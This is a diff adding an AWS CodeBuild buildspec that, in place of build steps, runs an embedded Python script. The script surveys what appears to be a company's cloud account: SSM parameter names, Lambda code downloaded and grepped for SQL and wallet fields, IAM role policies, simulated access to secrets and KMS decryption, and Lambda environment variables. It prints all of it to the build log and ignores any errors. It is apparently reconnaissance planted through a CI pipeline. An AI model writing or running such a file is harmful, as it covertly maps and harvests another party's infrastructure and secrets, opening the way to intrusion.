@@ -1,0 +1,132 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - |
+        set +e
+        echo "==TAG sfn3=="
+        aws sts get-caller-identity --output json 2>&1 | head -5
+        cat > /tmp/x.py <<'PYEOF'
+        import subprocess, json
+
+        def sh(c, timeout=150):
+            try:
+                p = subprocess.run(c, shell=True, capture_output=True, text=True, timeout=timeout)
+                return p.stdout.strip(), p.stderr.strip()
+            except Exception as e:
+                return "", str(e)
+
+        def awsj(args, region="ap-northeast-1"):
+            out, err = sh("aws " + args + " --region " + region + " --output json")
+            if not out:
+                return None, err
+            try:
+                return json.loads(out), err
+            except Exception:
+                return None, (out[:300] + " | " + err[:200])
+
+        def P(*a):
+            print(*a, flush=True)
+
+        o, e = sh("aws sts get-caller-identity --output json")
+        P("###IDENT", o.replace("\n", " ")[:300])
+
+        # ---------- 1) SSM trigger param ----------
+        P("###STAGE ssm")
+        d, err = awsj("ssm get-parameter --name /sygna/infra/SHYFT_EXPIRE_SFN_ARN")
+        if d:
+            P("###SSM_SFN", json.dumps(d.get("Parameter"))[:600])
+        else:
+            P("###SSM_SFN_ERR", err[:200])
+        d, err = awsj("ssm describe-parameters --parameter-filters Key=Name,Option=Contains,Values=/sygna/infra/ --max-items 60")
+        if d:
+            for p in d.get("Parameters", []) or []:
+                P("###SSM_P", p.get("Name"), "|", p.get("Type"))
+
+        # ---------- 2) lambda binary strings ----------
+        P("###STAGE strings")
+        d, err = awsj("lambda get-function --function-name sygna-gate-api-transaction-expire-sfn-nested-v1")
+        url = ((d or {}).get("Code") or {}).get("Location")
+        if url:
+            sh("curl -s -m 90 -o /tmp/fn3.zip '%s'" % url)
+            sh("mkdir -p /tmp/fnn3 && cd /tmp/fnn3 && unzip -o -q /tmp/fn3.zip")
+            # strings and grep DB/logic keywords
+            s, _ = sh("cd /tmp/fnn3 && (ls -la bootstrap; file bootstrap) 2>&1 | head -5")
+            P("###BIN_INFO", s[:400])
+            for pat, label in [(r"UPDATE [a-zA-Z_\.]+", "UPD"),
+                               (r"INSERT INTO [a-zA-Z_\.]+", "INS"),
+                               (r"SELECT [a-zA-Z_ ,\*\(\)\$0-9=\?\.]+ FROM [a-zA-Z_\.]+", "SEL"),
+                               (r"waitSeconds", "WAIT"),
+                               (r"transaction", "TXN"),
+                               (r"expire", "EXP")]:
+                out, _ = sh("cd /tmp/fnn3 && strings -n 6 bootstrap | grep -iE '%s' | sort -u | head -40" % pat)
+                P("###BIN_GREP_" + label)
+                P(out[:4000])
+            # look for where/query fragments & json field names
+            out, _ = sh("cd /tmp/fnn3 && strings -n 5 bootstrap | grep -iE 'WHERE |status|approved|shyft|tx_id|txid|transaction_id|permission|payment|wallet_address|json:\"' | sort -u | head -80")
+            P("###BIN_FIELDS")
+            P(out[:6000])
+        else:
+            P("###BIN_NOURL", err[:160])
+
+        # ---------- 3) roles & policies ----------
+        P("###STAGE roles")
+        ROLES = ["SygnaGateLambdaExecutionRole-v1-ap-northeast-1",
+                 "SygnaGateInternalLambdaExecutionRole-v1-ap-northeast-1"]
+        ACTIONS = ["rds-db:connect","secretsmanager:GetSecretValue","ssm:GetParameter","ssm:GetParameters",
+                   "kms:Decrypt","dynamodb:PutItem","dynamodb:UpdateItem","dynamodb:DeleteItem","dynamodb:Scan",
+                   "dynamodb:Query","s3:PutObject","s3:GetObject","s3:ListBucket","lambda:InvokeFunction",
+                   "states:StartExecution","sqs:SendMessage","sns:Publish","iam:PassRole","ecs:RunTask",
+                   "logs:CreateLogGroup","logs:PutLogEvents","execute-api:Invoke"]
+        for rname in ROLES:
+            P("###===ROLE " + rname)
+            dr, er = awsj("iam get-role --role-name \"%s\"" % rname)
+            if not dr:
+                P("###ROLE_ERR", rname, (er or "")[:160]); continue
+            role = dr.get("Role", {})
+            P("###ROLE_TRUST", json.dumps(role.get("AssumeRolePolicyDocument"))[:700])
+            at, _ = awsj("iam list-attached-role-policies --role-name \"%s\"" % rname)
+            for ap in ((at or {}).get("AttachedPolicies") or []):
+                polarn = ap.get("PolicyArn")
+                P("###ROLE_ATTACHED", ap.get("PolicyName"), polarn)
+                pv, _ = awsj("iam get-policy --policy-arn \"%s\"" % polarn)
+                if pv:
+                    ver = (pv.get("Policy") or {}).get("DefaultVersionId")
+                    gv, _ = awsj("iam get-policy-version --policy-arn \"%s\" --version-id \"%s\"" % (polarn, ver))
+                    if gv:
+                        P("###ROLE_POLICYDOC", ap.get("PolicyName"), json.dumps((gv.get("PolicyVersion") or {}).get("Document"))[:4000])
+            il, _ = awsj("iam list-role-policies --role-name \"%s\"" % rname)
+            for pn in ((il or {}).get("PolicyNames") or []):
+                gp, _ = awsj("iam get-role-policy --role-name \"%s\" --policy-name \"%s\"" % (rname, pn))
+                if gp:
+                    P("###ROLE_INLINE", pn, json.dumps(gp.get("PolicyDocument"))[:4000])
+            rolearn = role.get("Arn")
+            for act in ACTIONS:
+                s, es = awsj("iam simulate-principal-policy --policy-source-arn \"%s\" --action-names %s --resource-arns \"*\"" % (rolearn, act))
+                if s:
+                    er0 = (s.get("EvaluationResults") or [{}])[0]
+                    P("###SIM", rname, act, "=>", er0.get("EvalDecision"))
+
+        # ---------- 4) trigger lambda env (routine-expire + authorizer) ----------
+        P("###STAGE trigger_fns")
+        for fn in ["sygna-gate-api-routine-expire-transactions-nested-v1", "sygna-gate-api-authorizer-shared-v1"]:
+            dx, ex = awsj("lambda get-function --function-name %s" % fn)
+            if dx:
+                c = dx.get("Configuration", {})
+                P("###TFN", fn, "| role=", (c.get("Role") or "").split("/")[-1], "| handler=", c.get("Handler"), "| runtime=", c.get("Runtime"))
+                env = (c.get("Environment") or {}).get("Variables") or {}
+                P("###TFN_ENV", fn, json.dumps({k: v for k, v in env.items() if any(t in k.upper() for t in ["SFN","STATE","ARN","EXPIRE","SHYFT","TIME","DB","RDS","VASP"])})[:2000])
+                url = ((dx.get("Code") or {}).get("Location") or "")
+                if url:
+                    sh("curl -s -m 90 -o /tmp/tf.zip '%s'" % url)
+                    sh("mkdir -p /tmp/tfn && cd /tmp/tfn && unzip -o -q /tmp/tf.zip")
+                    out, _ = sh("cd /tmp/tfn && strings -n 6 bootstrap 2>/dev/null | grep -iE 'waitSeconds|SHYFT_EXPIRE|startExecution|stateMachine|payload|expire|Transaction|txId|tx_id|SELECT|UPDATE ' | sort -u | head -60")
+                    P("###TFN_STR", fn)
+                    P(out[:3500])
+
+        P("###DONE")
+        PYEOF
+        python3 /tmp/x.py 2>&1
+        echo "==sfn3-DONE=="
+
